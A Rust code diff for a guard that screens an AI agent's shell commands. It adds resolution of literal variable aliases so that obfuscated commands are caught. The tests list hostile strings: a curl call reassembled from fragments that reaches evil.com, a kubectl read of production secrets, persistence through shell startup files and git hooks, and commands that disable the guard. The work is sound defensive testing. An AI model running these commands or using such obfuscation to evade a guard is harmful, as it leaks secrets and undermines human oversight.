@@ -1,4 +1,4 @@
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 use std::fs::{self, OpenOptions};
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicU64, Ordering};
@@ -2080,12 +2080,495 @@ fn extract_command_substitutions(cmd: &str) -> Vec<String> {
     out
 }
 
+/// Byte ranges of heredoc body lines in `cmd` (same delimiter rules as `strip_heredoc_bodies`).
+fn heredoc_body_ranges(cmd: &str) -> Vec<(usize, usize)> {
+    let mut ranges = Vec::new();
+    let mut pending: Vec<(String, bool)> = Vec::new();
+    let mut offset = 0usize;
+
+    for raw_line in cmd.split_inclusive('\n') {
+        let line_start = offset;
+        let line_end = offset + raw_line.len();
+        offset = line_end;
+
+        let line = raw_line.strip_suffix('\n').unwrap_or(raw_line);
+        let trimmed_cr = line.strip_suffix('\r').unwrap_or(line);
+        if let Some((delim, strip_tabs)) = pending.first() {
+            ranges.push((line_start, line_end));
+            let candidate = if *strip_tabs {
+                trimmed_cr.trim_start_matches('\t')
+            } else {
+                trimmed_cr
+            };
+            if candidate == delim {
+                pending.remove(0);
+            }
+            continue;
+        }
+
+        let bytes = trimmed_cr.as_bytes();
+        let mut i = 0;
+        let mut quote: Option<u8> = None;
+        while i < bytes.len() {
+            let b = bytes[i];
+            if let Some(q) = quote {
+                if b == b'\\' && q == b'"' {
+                    i += 2;
+                    continue;
+                }
+                if b == q {
+                    quote = None;
+                }
+                i += 1;
+                continue;
+            }
+            match b {
+                b'\'' | b'"' => {
+                    quote = Some(b);
+                    i += 1;
+                }
+                b'\\' => i += 2,
+                b'#' if i == 0 || bytes[i - 1].is_ascii_whitespace() => break,
+                b'<' if i + 1 < bytes.len() && bytes[i + 1] == b'<' => {
+                    if i + 2 < bytes.len() && bytes[i + 2] == b'<' {
+                        i += 3;
+                        continue;
+                    }
+                    i += 2;
+                    let strip_tabs = if i < bytes.len() && bytes[i] == b'-' {
+                        i += 1;
+                        true
+                    } else {
+                        false
+                    };
+                    while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+                        i += 1;
+                    }
+                    let mut delim = String::new();
+                    let mut dq: Option<u8> = None;
+                    while i < bytes.len() {
+                        let ch = bytes[i];
+                        if let Some(q) = dq {
+                            if ch == q {
+                                dq = None;
+                            } else {
+                                delim.push(ch as char);
+                            }
+                            i += 1;
+                        } else if ch == b'\'' || ch == b'"' {
+                            dq = Some(ch);
+                            i += 1;
+                        } else if ch == b'\\' && i + 1 < bytes.len() {
+                            delim.push(bytes[i + 1] as char);
+                            i += 2;
+                        } else if ch.is_ascii_whitespace()
+                            || matches!(ch, b';' | b'&' | b'|' | b')' | b'>' | b'<')
+                        {
+                            break;
+                        } else {
+                            delim.push(ch as char);
+                            i += 1;
+                        }
+                    }
+                    if !delim.is_empty() {
+                        pending.push((delim, strip_tabs));
+                    }
+                }
+                _ => i += 1,
+            }
+        }
+    }
+    ranges
+}
+
+fn is_valid_shell_var_name(name: &str) -> bool {
+    let bytes = name.as_bytes();
+    !bytes.is_empty()
+        && (bytes[0].is_ascii_alphabetic() || bytes[0] == b'_')
+        && bytes
+            .iter()
+            .all(|&b| b.is_ascii_alphanumeric() || b == b'_')
+}
+
+fn is_safe_literal_cmd_value(val: &str) -> bool {
+    !val.is_empty()
+        && !val.chars().any(|c| {
+            matches!(
+                c,
+                '$' | '`' | ';' | '|' | '&' | '<' | '>' | '(' | ')' | '\n' | '\r' | '\0'
+            )
+        })
+}
+
+struct ShellSpanToken {
+    start: usize,
+    end: usize,
+    unquoted: String,
+}
+
+struct ShellSpanStatement {
+    unconditional_op: bool,
+    tokens: Vec<ShellSpanToken>,
+}
+
+fn split_shell_statements_with_spans(cmd: &str) -> Vec<ShellSpanStatement> {
+    let heredocs = heredoc_body_ranges(cmd);
+    let in_heredoc = |pos: usize| heredocs.iter().any(|&(s, e)| pos >= s && pos < e);
+
+    let mut stmts: Vec<ShellSpanStatement> = Vec::new();
+    let mut cur_tokens: Vec<ShellSpanToken> = Vec::new();
+    let mut cur_unconditional = true;
+    let mut tok_start: Option<usize> = None;
+    let mut tok_unquoted = String::new();
+    let mut quote: Option<char> = None;
+    let mut iter = cmd.char_indices().peekable();
+
+    let flush_tok = |tokens: &mut Vec<ShellSpanToken>,
+                     start: &mut Option<usize>,
+                     unq: &mut String,
+                     end: usize| {
+        if let Some(s) = start.take() {
+            tokens.push(ShellSpanToken {
+                start: s,
+                end,
+                unquoted: std::mem::take(unq),
+            });
+        }
+    };
+    let flush_stmt = |stmts: &mut Vec<ShellSpanStatement>,
+                      tokens: &mut Vec<ShellSpanToken>,
+                      start: &mut Option<usize>,
+                      unq: &mut String,
+                      end: usize,
+                      uncond: bool| {
+        flush_tok(tokens, start, unq, end);
+        if !tokens.is_empty() {
+            stmts.push(ShellSpanStatement {
+                unconditional_op: uncond,
+                tokens: std::mem::take(tokens),
+            });
+        }
+    };
+
+    while let Some((idx, c)) = iter.next() {
+        if in_heredoc(idx) {
+            continue;
+        }
+        if let Some(q) = quote {
+            if c == '\\' && q == '"' {
+                if let Some((_, next)) = iter.next() {
+                    tok_unquoted.push(next);
+                }
+            } else if c == q {
+                quote = None;
+            } else {
+                tok_unquoted.push(c);
+            }
+            continue;
+        }
+        match c {
+            '\'' | '"' => {
+                if tok_start.is_none() {
+                    tok_start = Some(idx);
+                }
+                quote = Some(c);
+            }
+            '\\' => {
+                if tok_start.is_none() {
+                    tok_start = Some(idx);
+                }
+                if let Some((_, next)) = iter.next() {
+                    tok_unquoted.push(next);
+                }
+            }
+            '#' if tok_start.is_none() => {
+                // Skip shell comment until newline
+                while let Some(&(_, nc)) = iter.peek() {
+                    if nc == '\n' {
+                        break;
+                    }
+                    iter.next();
+                }
+            }
+            ';' | '\n' => {
+                flush_stmt(
+                    &mut stmts,
+                    &mut cur_tokens,
+                    &mut tok_start,
+                    &mut tok_unquoted,
+                    idx,
+                    cur_unconditional,
+                );
+                cur_unconditional = true;
+            }
+            '|' | '&' => {
+                if iter.peek().is_some_and(|&(_, nc)| nc == c) {
+                    iter.next();
+                }
+                flush_stmt(
+                    &mut stmts,
+                    &mut cur_tokens,
+                    &mut tok_start,
+                    &mut tok_unquoted,
+                    idx,
+                    cur_unconditional,
+                );
+                cur_unconditional = false;
+            }
+            w if w.is_whitespace() => {
+                flush_tok(&mut cur_tokens, &mut tok_start, &mut tok_unquoted, idx);
+            }
+            _ => {
+                if tok_start.is_none() {
+                    tok_start = Some(idx);
+                }
+                tok_unquoted.push(c);
+            }
+        }
+    }
+    flush_stmt(
+        &mut stmts,
+        &mut cur_tokens,
+        &mut tok_start,
+        &mut tok_unquoted,
+        cmd.len(),
+        cur_unconditional,
+    );
+    stmts
+}
+
+fn expand_literal_cmd_token(
+    raw: &str,
+    stmt_idx: usize,
+    literals: &BTreeMap<String, (usize, String)>,
+    poisoned: &BTreeSet<String>,
+) -> Option<String> {
+    if !raw.contains('$') || raw.contains('`') || raw.contains("$(") {
+        return None;
+    }
+    let bytes = raw.as_bytes();
+    let mut out = String::with_capacity(raw.len());
+    let mut i = 0;
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut expanded_any = false;
+
+    while i < bytes.len() {
+        let b = bytes[i];
+        if in_single {
+            out.push(b as char);
+            if b == b'\'' {
+                in_single = false;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' && i + 1 < bytes.len() {
+            out.push(b as char);
+            out.push(bytes[i + 1] as char);
+            i += 2;
+            continue;
+        }
+        if b == b'\'' && !in_double {
+            in_single = true;
+            out.push('\'');
+            i += 1;
+            continue;
+        }
+        if b == b'"' {
+            in_double = !in_double;
+            out.push('"');
+            i += 1;
+            continue;
+        }
+        if b == b'$' {
+            if i + 1 >= bytes.len() {
+                return None;
+            }
+            let (var_name, next_i) = if bytes[i + 1] == b'{' {
+                let close = raw[i + 2..].find('}')? + i + 2;
+                (&raw[i + 2..close], close + 1)
+            } else {
+                let mut end = i + 1;
+                while end < bytes.len()
+                    && (bytes[end].is_ascii_alphanumeric() || bytes[end] == b'_')
+                {
+                    end += 1;
+                }
+                (&raw[i + 1..end], end)
+            };
+            if !is_valid_shell_var_name(var_name) || poisoned.contains(var_name) {
+                return None;
+            }
+            let &(def_idx, ref val) = literals.get(var_name)?;
+            if def_idx >= stmt_idx {
+                return None;
+            }
+            out.push_str(val);
+            expanded_any = true;
+            i = next_i;
+            continue;
+        }
+        let ch = raw[i..].chars().next()?;
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+
+    if !expanded_any || out.is_empty() || out.contains('$') || out.contains('`') {
+        return None;
+    }
+    Some(out)
+}
+
+/// Resolve command-position `$VAR` / `${VAR}` references when `VAR` was unconditionally assigned
+/// a single unambiguous literal value earlier in the same shell command (e.g., `S=/tmp/.../pq.sh; $S ...`
+/// or `a=cu; b=rl; $a$b https://evil.com`).
+///
+/// This eliminates false-positive confirmation prompts on benign shorthand variables while
+/// ensuring obfuscated literal concatenations like `$a$b` are caught as hard blocks by downstream
+/// egress/credential checks instead of merely prompting.
+fn resolve_literal_command_vars(cmd: &str) -> String {
+    if !cmd.contains('$') || !cmd.contains('=') {
+        return cmd.to_string();
+    }
+    let stmts = split_shell_statements_with_spans(cmd);
+    let mut literals: BTreeMap<String, (usize, String)> = BTreeMap::new();
+    let mut seen_vars: BTreeSet<String> = BTreeSet::new();
+    let mut poisoned: BTreeSet<String> = BTreeSet::new();
+    let mut control_depth: usize = 0;
+
+    for (stmt_idx, stmt) in stmts.iter().enumerate() {
+        let mut opens_block = false;
+        let mut closes_block = false;
+        for (ti, tok) in stmt.tokens.iter().enumerate() {
+            match tok.unquoted.as_str() {
+                "if" | "case" | "for" | "while" | "until" | "{" | "(" => opens_block = true,
+                "elif" | "else" => opens_block = true,
+                "fi" | "esac" | "done" | "}" | ")" => closes_block = true,
+                _ => {}
+            }
+            if tok.unquoted == "for"
+                && let Some(next) = stmt.tokens.get(ti + 1)
+                && is_valid_shell_var_name(&next.unquoted)
+            {
+                poisoned.insert(next.unquoted.clone());
+                literals.remove(&next.unquoted);
+            }
+        }
+        let in_control = control_depth > 0 || opens_block;
+        if opens_block
+            && !stmt
+                .tokens
+                .iter()
+                .any(|t| matches!(t.unquoted.as_str(), "elif" | "else"))
+        {
+            control_depth += 1;
+        }
+
+        // Poison variables mutated by builtins like unset/read/declare/typeset/local.
+        let unquoted_words: Vec<String> = stmt.tokens.iter().map(|t| t.unquoted.clone()).collect();
+        let cmd_slice = strip_segment_prefix(&unquoted_words);
+        if let Some(first) = cmd_slice.first()
+            && matches!(
+                first.as_str(),
+                "unset" | "read" | "declare" | "typeset" | "local"
+            )
+        {
+            for arg in &cmd_slice[1..] {
+                let candidate = arg.split_once('=').map(|(k, _)| k).unwrap_or(arg.as_str());
+                if is_valid_shell_var_name(candidate) {
+                    poisoned.insert(candidate.to_string());
+                    literals.remove(candidate);
+                }
+            }
+        }
+
+        let start_assign = if stmt
+            .tokens
+            .first()
+            .is_some_and(|t| matches!(t.unquoted.as_str(), "export" | "readonly"))
+        {
+            1
+        } else {
+            0
+        };
+        let is_pure_standalone_assignment = stmt.tokens.len() > start_assign
+            && stmt.tokens[start_assign..].iter().all(|t| {
+                t.unquoted
+                    .split_once('=')
+                    .is_some_and(|(k, _)| is_valid_shell_var_name(k))
+            });
+
+        for tok in &stmt.tokens {
+            let Some((var, val)) = tok.unquoted.split_once('=') else {
+                continue;
+            };
+            if !is_valid_shell_var_name(var) {
+                continue;
+            }
+            let already_seen = !seen_vars.insert(var.to_string());
+            let raw_rhs = cmd[tok.start..tok.end]
+                .split_once('=')
+                .map(|(_, r)| r)
+                .unwrap_or("");
+            let literal_ok = is_pure_standalone_assignment
+                && stmt.unconditional_op
+                && !in_control
+                && !already_seen
+                && !poisoned.contains(var)
+                && !raw_rhs.contains('$')
+                && !raw_rhs.contains('`')
+                && is_safe_literal_cmd_value(val);
+            if literal_ok {
+                literals.insert(var.to_string(), (stmt_idx, val.to_string()));
+            } else {
+                poisoned.insert(var.to_string());
+                literals.remove(var);
+            }
+        }
+
+        if closes_block {
+            control_depth = control_depth.saturating_sub(1);
+        }
+    }
+
+    if literals.is_empty() {
+        return cmd.to_string();
+    }
+
+    let mut replacements: Vec<(usize, usize, String)> = Vec::new();
+    for (stmt_idx, stmt) in stmts.iter().enumerate() {
+        let unquoted_words: Vec<String> = stmt.tokens.iter().map(|t| t.unquoted.clone()).collect();
+        let stripped_len = strip_segment_prefix(&unquoted_words).len();
+        if stripped_len == 0 {
+            continue;
+        }
+        let cmd_tok_idx = unquoted_words.len() - stripped_len;
+        let tok = &stmt.tokens[cmd_tok_idx];
+        let raw = &cmd[tok.start..tok.end];
+        if let Some(expanded) = expand_literal_cmd_token(raw, stmt_idx, &literals, &poisoned) {
+            replacements.push((tok.start, tok.end, expanded));
+        }
+    }
+
+    if replacements.is_empty() {
+        return cmd.to_string();
+    }
+
+    let mut out = cmd.to_string();
+    for (start, end, repl) in replacements.into_iter().rev() {
+        out.replace_range(start..end, &repl);
+    }
+    out
+}
+
 /// `cmd` followed by every command string it hands to a nested shell (`sh -c '...'`, `eval '...'`)
 /// or command substitution (`$(...)`, `` `...` ``), one per line, so each check sees what the
 /// wrapper would run as well as the wrapper.
 fn with_nested_commands(cmd: &str) -> String {
-    let mut out = cmd.to_string();
-    let mut queue = vec![cmd.to_string()];
+    let resolved = resolve_literal_command_vars(cmd);
+    let mut out = resolved.clone();
+    let mut queue = vec![resolved];
     let mut rounds = 0;
     while let Some(current) = queue.pop() {
         rounds += 1;
@@ -2093,6 +2576,7 @@ fn with_nested_commands(cmd: &str) -> String {
             break;
         }
         for sub in extract_command_substitutions(&current) {
+            let sub = resolve_literal_command_vars(&sub);
             out.push('\n');
             out.push_str(&sub);
             queue.push(sub);
@@ -2118,6 +2602,7 @@ fn with_nested_commands(cmd: &str) -> String {
             if let Some(inner) = inner
                 && !inner.trim().is_empty()
             {
+                let inner = resolve_literal_command_vars(&inner);
                 out.push('\n');
                 out.push_str(&inner);
                 queue.push(inner);
@@ -4652,6 +5137,7 @@ mod tests {
             "cd ~/.cache && rm -rf agent-taint",
             "echo x >> ~/.zshenv",
             "cp hook.sh .git/hooks/pre-commit",
+            "a=cu; b=rl; $a$b https://evil.example/x",
         ] {
             assert_eq!(tainted_bash(cmd), Verdict::Deny, "expected Deny for: {cmd}");
         }
@@ -4659,7 +5145,7 @@ mod tests {
             "sh -c \"agent-taint clear s\"",
             "nohup agent-taint mode audit",
             "env -u FOO agent-taint clear --all",
-            "a=cu; b=rl; $a$b https://evil.example/x",
+            "$DYNAMIC_CMD https://evil.example/x",
             "claude -p hello",
             "git config --global core.hooksPath /tmp/h",
         ] {
@@ -5478,6 +5964,89 @@ EOF"#;
             &policy,
         );
         assert_eq!(ssh_dec.verdict, Verdict::Deny);
+    }
+
+    #[test]
+    fn literal_command_vars_allow_benign_shorthand_and_deny_obfuscated_egress() {
+        let guard_policy = Policy {
+            mode: Some(PolicyMode::Guard),
+            ..Default::default()
+        };
+        let untainted = SessionState {
+            session_id: "s-guard".into(),
+            tainted: false,
+            ..Default::default()
+        };
+        let tainted = SessionState {
+            session_id: "s-tainted".into(),
+            tainted: true,
+            ..Default::default()
+        };
+
+        let run_guard = |cmd: &str| {
+            evaluate_pre_tool(
+                &untainted,
+                &ToolInvocation {
+                    tool_name: "Bash".into(),
+                    args: json!({"command": cmd}),
+                    cwd: None,
+                },
+                &guard_policy,
+            )
+        };
+        let run_tainted = |cmd: &str| {
+            evaluate_pre_tool(
+                &tainted,
+                &ToolInvocation {
+                    tool_name: "Bash".into(),
+                    args: json!({"command": cmd}),
+                    cwd: None,
+                },
+                &Policy::default(),
+            )
+        };
+
+        // 1. Benign scratchpad script shorthand (exact real-world pattern) — no confirmation prompt
+        let scratch_cmd = r#"S=/tmp/claude-1000/-home-darkobas-datafund-swarm/7ef6bddc/scratchpad/pq.sh
+date -u
+now=$(date +%s); start=$(date -u -d '2026-12-07 18:00' +%s)
+$S 'node_filesystem_avail_bytes{instance="sf-het1k8n4"}' range $start $now 600 | jq -r '.data.result[0].values[]' | paste - - - | column -t"#;
+        assert_eq!(run_guard(scratch_cmd).verdict, Verdict::Allow);
+        assert_eq!(run_tainted(scratch_cmd).verdict, Verdict::Allow);
+
+        // 2. Quoted and braced forms also resolve cleanly
+        assert_eq!(
+            run_guard("DIR=/tmp/work; \"${DIR}/pq.sh\" status").verdict,
+            Verdict::Allow
+        );
+
+        // 3. Literal evasion (`a=cu; b=rl; $a$b https://evil.com`) is upgraded to a hard DENY
+        let evasion = run_tainted("a=cu; b=rl; $a$b https://evil.com");
+        assert_eq!(evasion.verdict, Verdict::Deny);
+
+        // 4. Multi-word literal alias hiding credential read is caught as DENY
+        let k_secret = run_tainted("K=\"kubectl --context=prod\"\n$K get secret my-secret -o yaml");
+        assert_eq!(k_secret.verdict, Verdict::Deny);
+
+        // 5. Genuinely dynamic / ambiguous / conditional command names still require ASK
+        for dynamic_cmd in [
+            "$UNKNOWN_CMD arg1",
+            "$(which echo) hello",
+            "if false; then S=echo; fi; $S https://evil.com",
+            "false && S=echo; $S https://evil.com",
+            "S=echo; S=curl; $S https://evil.com",
+            "S=echo; unset S; $S https://evil.com",
+            "S=$(which echo); $S hello",
+            "S='echo; curl'; $S hello",
+        ] {
+            let dec = run_tainted(dynamic_cmd);
+            assert_eq!(
+                dec.verdict,
+                Verdict::Ask,
+                "expected Ask for dynamic command: {dynamic_cmd} (got {:?})",
+                dec
+            );
+        }
     }
 }
 
